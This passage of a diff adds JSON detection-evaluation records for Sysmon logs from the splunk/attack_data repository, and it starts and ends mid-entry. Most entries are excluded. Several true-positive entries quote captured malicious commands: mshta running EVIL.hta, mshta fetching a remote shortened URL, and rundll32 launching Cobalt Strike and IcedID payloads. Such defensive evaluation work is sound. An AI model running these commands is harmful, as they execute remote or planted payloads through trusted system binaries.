+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1546.002/scrnsave_reg/sysmon.log",
+   "size": 51298255,
+   "event_ids": {
+    "1": 885,
+    "3": 4566,
+    "7": 4,
+    "11": 59
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S109",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1546.003/atomic_red_team/windows-sysmon.log",
+   "size": 21708778,
+   "event_ids": {
+    "1": 409,
+    "3": 272,
+    "7": 0,
+    "11": 251
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S110",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1546.008/snapattack/snapattack.log",
+   "size": 1614,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S111",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1546.009/snapattack/registry.log",
+   "size": 1109,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S112",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1546.009/snapattack/snapattack.log",
+   "size": 1584,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S113",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1547.001/snapattack/snapattack.log",
+   "size": 1384,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S114",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1547.009/snapattack/snapattack.log",
+   "size": 2456,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 1
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S115",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1547.012/print_reg/sysmon.log",
+   "size": 28115621,
+   "event_ids": {
+    "1": 444,
+    "3": 4413,
+    "7": 0,
+    "11": 8
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S116",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1547.012/printnightmare/mimikatz-windows-sysmon.log",
+   "size": 119929781,
+   "event_ids": {
+    "1": 584,
+    "3": 1532,
+    "7": 39903,
+    "11": 913
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S117",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1547.012/snapattack/snapattack.log",
+   "size": 2032,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 1
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S118",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1548.002/slui/windows-sysmon.log",
+   "size": 22271474,
+   "event_ids": {
+    "1": 281,
+    "3": 564,
+    "7": 1,
+    "11": 183
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S119",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1548/darkside_cmstp_com/windows-sysmon.log",
+   "size": 189888667,
+   "event_ids": {
+    "1": 1141,
+    "3": 6207,
+    "7": 223,
+    "11": 16334
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S120",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1548/uac_bypass/windows-sysmon.log",
+   "size": 25603330,
+   "event_ids": {
+    "1": 477,
+    "3": 1218,
+    "7": 2,
+    "11": 189
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S121",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1548/uac_bypass/windows-sysmon2.log",
+   "size": 23729614,
+   "event_ids": {
+    "1": 246,
+    "3": 714,
+    "7": 6871,
+    "11": 8
+   },
+   "binaries": [
+    "mshta"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "M10"
+   ],
+   "commands": [
+    "C:\\Windows\\SysWOW64\\mshta.exe C:\\Users\\Public\\EVIL.hta",
+    "C:\\Windows\\SysWOW64\\mshta.exe C:\\Users\\Public\\EVIL.hta",
+    "C:\\Windows\\SysWOW64\\mshta.exe C:\\Users\\Public\\EVIL.hta",
+    "C:\\Windows\\SysWOW64\\mshta.exe C:\\Users\\Public\\EVIL.hta"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EX4-S122",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1552/snapattack/snapattack.log",
+   "size": 3809,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S123",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1553.002/snapattack/snapattack.log",
+   "size": 3314,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 1,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S124",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1555.003/snapattack/snapattack.log",
+   "size": 9525,
+   "event_ids": {
+    "1": 2,
+    "3": 0,
+    "7": 0,
+    "11": 1
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S125",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1556.002/snapattack/snapattack.log",
+   "size": 1254,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S126",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1558.003/rubeus/windows-sysmon.log",
+   "size": 22377812,
+   "event_ids": {
+    "1": 17,
+    "3": 37,
+    "7": 404,
+    "11": 128
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S127",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1560.002/snapattack/snapattack.log",
+   "size": 1981,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S128",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1562.001/snapattack/snapattack.log",
+   "size": 1215,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 1
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S129",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1562.001/win_app_defender_disabling/windows-sysmon.log",
+   "size": 20091826,
+   "event_ids": {
+    "1": 349,
+    "3": 627,
+    "7": 15,
+    "11": 143
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S130",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1562.004/atomic_red_team/windows-sysmon.log",
+   "size": 25558185,
+   "event_ids": {
+    "1": 642,
+    "3": 36,
+    "7": 0,
+    "11": 825
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S131",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1562.004/snapattack/snapattack.log",
+   "size": 1644,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S132",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1562.009/snapattack/snapattack.log",
+   "size": 1208,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S133",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1562/snapattack/snapattack.log",
+   "size": 9019,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S134",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1564/snapattack/snapattack.log",
+   "size": 1499,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S135",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1566.001/datasets/windows-sysmon.log",
+   "size": 91182945,
+   "event_ids": {
+    "1": 1230,
+    "3": 3541,
+    "7": 423,
+    "11": 2126
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R1",
+    "R16"
+   ],
+   "commands": [
+    "rundll32 ..\\Holed.fisk,StartW",
+    "rundll32 ..\\Holed.fisk,StartW"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EX4-S136",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1566.001/datasets2/windows-sysmon.log",
+   "size": 32185000,
+   "event_ids": {
+    "1": 174,
+    "3": 1549,
+    "7": 197,
+    "11": 1684
+   },
+   "binaries": [
+    "mshta"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "M9"
+   ],
+   "commands": [
+    "\"mshta\"\"https:\\\\j.mp\\obi3zfngcbyc56rcegve\"",
+    "\"mshta\"\"https:\\\\j.mp\\obi3zfngcbyc56rcegve\""
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EX4-S137",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1566.001/macro/windows-sysmon.log",
+   "size": 38942255,
+   "event_ids": {
+    "1": 222,
+    "3": 476,
+    "7": 5844,
+    "11": 2173
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S138",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1566.001/macro/windows-sysmon_cabinf.log",
+   "size": 27770630,
+   "event_ids": {
+    "1": 159,
+    "3": 538,
+    "7": 4148,
+    "11": 1803
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S139",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1566.001/office_doc_abuses_rels/sysmon.log",
+   "size": 41338452,
+   "event_ids": {
+    "1": 248,
+    "3": 648,
+    "7": 4,
+    "11": 1790
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S140",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1566.001/phishing_pdf_uri/sysmon.log",
+   "size": 22854558,
+   "event_ids": {
+    "1": 267,
+    "3": 695,
+    "7": 1,
+    "11": 47
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S141",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1566/snapattack/snapattack.log",
+   "size": 2472,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S142",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1567.002/snapattack/snapattack.log",
+   "size": 7762,
+   "event_ids": {
+    "1": 1,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S143",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1567/snapattack/snapattack.log",
+   "size": 4126,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S144",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1569/snapattack/snapattack.log",
+   "size": 3654,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S145",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1570/snapattack/snapattack.log",
+   "size": 4122,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S146",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1572/snapattack/snapattack.log",
+   "size": 10344,
+   "event_ids": {
+    "1": 0,
+    "3": 1,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S147",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1574.002/snapattack/snapattack.log",
+   "size": 15402,
+   "event_ids": {
+    "1": 1,
+    "3": 0,
+    "7": 1,
+    "11": 2
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S148",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1574.008/snapattack/snapattack.log",
+   "size": 7666,
+   "event_ids": {
+    "1": 1,
+    "3": 1,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S149",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1574/snapattack/snapattack.log",
+   "size": 5835,
+   "event_ids": {
+    "1": 1,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S150",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1589.001/snapattack/snapattack.log",
+   "size": 1214,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S151",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1590/snapattack/snapattack.log",
+   "size": 2626,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S152",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1595.001/snapattack/snapattack.log",
+   "size": 1192,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 1
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S153",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1595/snapattack/snapattack.log",
+   "size": 1541,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S154",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1608.001/snapattack/snapattack.log",
+   "size": 4790,
+   "event_ids": {
+    "1": 0,
+    "3": 0,
+    "7": 0,
+    "11": 2
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S155",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/T1608/snapattack/snapattack.log",
+   "size": 17998,
+   "event_ids": {
+    "1": 1,
+    "3": 0,
+    "7": 0,
+    "11": 5
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S156",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/attack_techniques/t1547.014/active_setup_stubpath/sysmon.log",
+   "size": 24717320,
+   "event_ids": {
+    "1": 426,
+    "3": 5026,
+    "7": 2,
+    "11": 5
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S157",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/honeypots/casper/datasets1/windows-sysmon.log",
+   "size": 53141361,
+   "event_ids": {
+    "1": 1006,
+    "3": 2900,
+    "7": 1,
+    "11": 907
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S158",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/agent_tesla/agent_tesla_tor_dns_query/sysmon.log",
+   "size": 23992113,
+   "event_ids": {
+    "1": 177,
+    "3": 869,
+    "7": 5697,
+    "11": 26
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S159",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/azorult/sysmon.log",
+   "size": 52036939,
+   "event_ids": {
+    "1": 430,
+    "3": 861,
+    "7": 3,
+    "11": 53
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S160",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/brute_ratel/brute_duplicate_token/sysmon.log",
+   "size": 22067671,
+   "event_ids": {
+    "1": 143,
+    "3": 644,
+    "7": 6332,
+    "11": 7
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S161",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/brute_ratel/create_remote_thread/sysmon.log",
+   "size": 32940148,
+   "event_ids": {
+    "1": 218,
+    "3": 864,
+    "7": 9773,
+    "11": 8
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S162",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/brute_ratel/loading_samlib/sysmon.log",
+   "size": 33820051,
+   "event_ids": {
+    "1": 219,
+    "3": 905,
+    "7": 9752,
+    "11": 11
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S163",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/brute_ratel/wallpaper_via_transcodedwallpaper/sysmon.log",
+   "size": 99365410,
+   "event_ids": {
+    "1": 142,
+    "3": 477,
+    "7": 6281,
+    "11": 15
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S164",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/chaos_ransomware/spread_in_root_drives/sysmon.log",
+   "size": 45456905,
+   "event_ids": {
+    "1": 293,
+    "3": 1180,
+    "7": 7980,
+    "11": 5918
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S165",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/chaos_ransomware/sysmon.log",
+   "size": 26538613,
+   "event_ids": {
+    "1": 223,
+    "3": 510,
+    "7": 4302,
+    "11": 909
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S166",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/clop/clop_a/windows-sysmon.log",
+   "size": 79224673,
+   "event_ids": {
+    "1": 980,
+    "3": 2583,
+    "7": 15,
+    "11": 2083
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S167",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/clop/clop_b/windows-sysmon.log",
+   "size": 165946292,
+   "event_ids": {
+    "1": 1724,
+    "3": 2083,
+    "7": 14,
+    "11": 972
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S168",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/conti/conti-cobalt/windows-sysmon.log",
+   "size": 37310459,
+   "event_ids": {
+    "1": 229,
+    "3": 1821,
+    "7": 9677,
+    "11": 1428
+   },
+   "binaries": [
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "R1",
+    "R12",
+    "R13",
+    "R14",
+    "R15"
+   ],
+   "commands": [
+    "C:\\Windows\\sysnative\\rundll32.exe",
+    "C:\\Windows\\sysnative\\rundll32.exe",
+    "C:\\Windows\\sysnative\\rundll32.exe",
+    "C:\\Windows\\sysnative\\rundll32.exe",
+    "rundll32.exe c:\\programdata\\x64.dll StartW",
+    "rundll32.exe c:\\programdata\\x64.dll StartW",
+    "C:\\Windows\\syswow64\\rundll32.exe",
+    "C:\\Windows\\syswow64\\rundll32.exe"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EX4-S169",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/fin7/fin7_js_2/sysmon.log",
+   "size": 128145113,
+   "event_ids": {
+    "1": 221,
+    "3": 523,
+    "7": 98,
+    "11": 13
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S170",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/fin7/fin7_macro_js_1/sysmon.log",
+   "size": 42563930,
+   "event_ids": {
+    "1": 473,
+    "3": 1329,
+    "7": 5774,
+    "11": 238
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S171",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/icedid/phish_icedid/windows-sysmon.log",
+   "size": 78388167,
+   "event_ids": {
+    "1": 990,
+    "3": 3910,
+    "7": 4,
+    "11": 1921
+   },
+   "binaries": [
+    "mshta",
+    "rundll32"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "M2",
+    "M4",
+    "R1"
+   ],
+   "commands": [
+    "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Temp\\iceid\\collectionBoxConst.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} ",
+    "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit",
+    "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Temp\\collectionBoxConst.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} ",
+    "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit",
+    "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit",
+    "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Temp\\iceid\\collectionBoxConst.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} ",
+    "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit",
+    "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit"
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EX4-S172",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/icedid/simulated_icedid/windows-sysmon.log",
